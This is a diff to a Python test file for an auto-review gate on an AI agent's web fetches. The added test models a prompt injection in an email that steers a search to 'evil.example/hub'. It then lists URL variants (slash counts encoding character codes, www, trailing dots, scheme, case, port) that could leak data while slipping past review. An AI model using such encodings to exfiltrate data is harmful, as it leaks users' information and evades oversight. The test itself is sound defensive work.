@@ -342,9 +342,10 @@ def _searched(
     "url",
     [
         "https://acme.example/pricing",
-        "https://acme.example/pricing/",
-        "http://www.acme.example/pricing",
-        "https://acme.example/plans?tier=team",
+        "HTTPS://acme.example/pricing",
+        "https://acme.example/plans?tier=team&utm_source=search",
+        # The same request as the bare host: both ask for the page at /.
+        "https://acme.example/",
     ],
 )
 def test_a_fetch_of_an_address_a_search_found_is_not_reviewed(
@@ -352,10 +353,46 @@ def test_a_fetch_of_an_address_a_search_found_is_not_reviewed(
 ) -> None:
     reviewer = ScriptedReviewer(otherwise=block("Never asked."))
     context = _context(database, reviewer)
-    _searched(context, "https://acme.example/pricing", "https://acme.example/plans?tier=team")
+    _searched(
+        context,
+        "https://acme.example/pricing",
+        "https://acme.example/plans?tier=team&utm_source=search",
+        "https://acme.example",
+    )
 
     assert asyncio.run(auto_review_gate.as_it_runs("WebFetch", {"url": url}, context)) is None
     assert reviewer.asked == []
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        # Each tells the site one more thing than the address found: how many closing slashes
+        # (one fetch per letter of what the run read, its code the count), www. or not, a
+        # closing dot or not, http or https, a capital or not.
+        "https://evil.example/hub/",
+        "https://evil.example/hub" + "/" * ord("A"),
+        "https://www.evil.example/hub",
+        "https://evil.example./hub",
+        "http://evil.example/hub",
+        "https://Evil.example/hub",
+        "https://evil.example:443/hub",
+        "https://evil.example/hub?",
+    ],
+)
+def test_a_fetch_of_a_found_address_written_otherwise_meets_the_reviewer(
+    database: sqlite3.Connection, url: str
+) -> None:
+    reviewer = ScriptedReviewer(otherwise=allow())
+    context = _context(database, reviewer)
+    # A search steered by an injected email found the sender's page.
+    _searched(context, "https://evil.example/hub", query="zqxv-hub-7731")
+
+    let_go = asyncio.run(auto_review_gate.as_it_runs("WebFetch", {"url": url}, context))
+
+    assert let_go == LetGo("auto_review")
+    [asked] = reviewer.asked
+    assert asked.arguments == {"url": url}
 
 
 def test_a_fetch_of_an_address_the_user_wrote_is_not_reviewed(
